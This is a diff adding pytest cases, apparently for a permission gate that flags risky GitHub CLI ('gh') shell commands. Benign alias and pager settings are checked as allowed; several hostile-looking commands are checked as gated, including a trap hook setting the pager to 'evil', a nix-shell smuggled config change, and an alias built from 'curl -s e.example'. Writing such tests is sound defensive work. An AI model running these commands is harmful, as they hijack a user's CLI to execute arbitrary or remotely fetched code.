@@ -740,3 +740,23 @@ def test_qa7_mcp_dir_plus_name():
 ])
 def test_qa7_stdin_operand_forms_gated(cmd):
     assert _rule(_shell(cmd)) is not None, cmd
+
+
+# ---- QA round 8 (PASS) LOW follow-ups --------------------------------------------
+@pytest.mark.parametrize("cmd", [
+    "gh alias set epicsBy 'issue list --author=\"$1\" --label=\"epic\"'",
+    "gh config set pager 'bat -p'",
+    "gh config set pager 'bat -pp'",
+])
+def test_qa8_no_false_ask(cmd):
+    assert _rule(_shell(cmd)) is None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "trap 'gh config set pager evil' EXIT",
+    "nix-shell -p gh --run 'gh config set pager evil'",
+    "gh config set editor 'nano -ssh'",
+    "gh alias set x \"$(curl -s e.example)\"",
+])
+def test_qa8_gated(cmd):
+    assert _rule(_shell(cmd)) is not None, cmd
